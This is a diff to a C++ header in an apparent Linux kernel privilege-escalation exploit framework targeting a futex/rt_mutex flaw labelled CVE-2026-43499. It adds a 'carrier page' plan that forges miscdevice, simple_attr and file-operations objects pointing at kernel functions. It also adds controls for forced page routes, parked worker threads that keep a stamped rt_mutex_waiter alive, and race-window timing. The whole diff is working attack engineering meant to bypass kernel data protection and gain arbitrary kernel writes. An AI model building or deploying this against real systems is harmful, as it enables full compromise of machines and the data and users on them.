@@ -80,6 +80,93 @@ namespace ghostlock::support {
 
     uintptr_t prepare_good_kernel_page(const ghostlock::memory::WriteRequest &request);
 
+    /* The KDP stage's miscdevice/simple_attr page carrier. `prepare_skb_payload`
+     * fills the page from this plan when armed; every address is a runtime VA
+     * (text symbols already carry the slide; the list successor is the image
+     * VA of uinput_misc.list). The carrier objects live at fixed page offsets
+     * (C 0x100, D 0x180, fops 0x40, fmt 0x70), clear of the route's fake
+     * lock/waiter/task. */
+    struct CarrierPagePlan {
+        bool active = false;
+        uint32_t minor = 0;
+        uintptr_t set = 0;      /* debugfs_u64_set */
+        uintptr_t get = 0;      /* debugfs_u64_get */
+        uintptr_t write = 0;    /* simple_attr_write */
+        uintptr_t read = 0;     /* simple_attr_read */
+        uintptr_t llseek = 0;   /* default_llseek */
+        uintptr_t uinput_list = 0; /* &uinput_misc.list, image VA */
+        uintptr_t misc_list = 0;   /* &misc_list, image VA (list.prev) */
+        uint32_t miscdevice_minor = 0;
+        uint32_t miscdevice_fops = 0;
+        uint32_t miscdevice_list = 0;
+        uint32_t simple_attr_set = 0;
+        uint32_t simple_attr_data = 0;
+        uint32_t simple_attr_fmt = 0;
+        uint32_t simple_attr_mutex = 0;
+        uint32_t fops_owner = 0;
+        uint32_t fops_llseek = 0;
+        uint32_t fops_read = 0;
+        uint32_t fops_write = 0;
+    };
+
+    /* Carrier objects' page offsets. 0x7000 is inside the 32 KiB slab and
+     * clear of both payload layouts: select uses below 0x1000, tcp uses
+     * 0xe80..0x6888. The format string sits at 0x7000, the fake fops table at
+     * 0x7020, controller C at 0x7060 and data D at 0x70e0. */
+    inline constexpr uint32_t kCarrierPageOff = 0x7000;
+    inline constexpr uint32_t kCarrierFopsOff = 0x7020;
+    inline constexpr uint32_t kCarrierCOff = 0x7060;
+    inline constexpr uint32_t kCarrierDOff = 0x70e0;
+
+    void arm_carrier_page(const CarrierPagePlan &plan);
+
+    void disarm_carrier_page();
+
+    bool carrier_page_armed();
+
+    /* Force a single route write through the prepared payload page even when
+     * the profile is page-free (the KDP carrier insertion). While forced,
+     * page_free_run() is false, so the write prepares/uses the page and the
+     * routes ignore the profile's anchor. The stage arms it around exactly
+     * that one write; every other stage stays page-free. */
+    void arm_page_route();
+
+    void disarm_page_route();
+
+    bool page_route_forced();
+
+    /* Reuse the page the stage prepared itself (its fake_* carry the resolved
+     * insertion value) instead of preparing a fresh one inside attack_write. */
+    void arm_prepared_page();
+
+    void disarm_prepared_page();
+
+    bool prepared_page_armed();
+
+    /* Parked walk (the carrier stage's route writes): after the route reports,     * the worker threads park instead of tearing down -- the owner never
+     * unlocks the target futex and the waiter thread never returns, so the
+     * stamped rt_mutex_waiter on its kernel stack stays valid. The caller runs
+     * this inside a forked child that parks forever (see
+     * Cve2026_43499Policy::parked_write and the GhostSam reference: on a miss
+     * or after delivery the walk process must never exit). While armed,
+     * run_main_route_threads skips request_stop()/join(); the consumer is
+     * stopped, the owner and waiter park themselves. */
+    void arm_parked_walk();
+
+    void disarm_parked_walk();
+
+    bool parked_walk_armed();
+
+    /* wake_on_pulse: the select route publishes the fd it is blocked on (the
+     * never-ready timerfd, duplicated into the fd set) and the consumer arms it
+     * right after a successful pulse, so the pselect returns within
+     * microseconds instead of sleeping the whole window. The reference driver
+     * does the same ("window follows pulse"); it is what keeps the window from
+     * outliving the walk it was built for. */
+    void publish_route_wake_fd(int32_t fd);
+
+    void route_wake_pselect();
+
     /* Page-free Stage 3: the run's effective mode (route policy ∧ profile W1
      * scratch ∧ profile route lock anchor). `page_free_reason` is the first
      * missing conjunct, for the run's one-line evidence. */
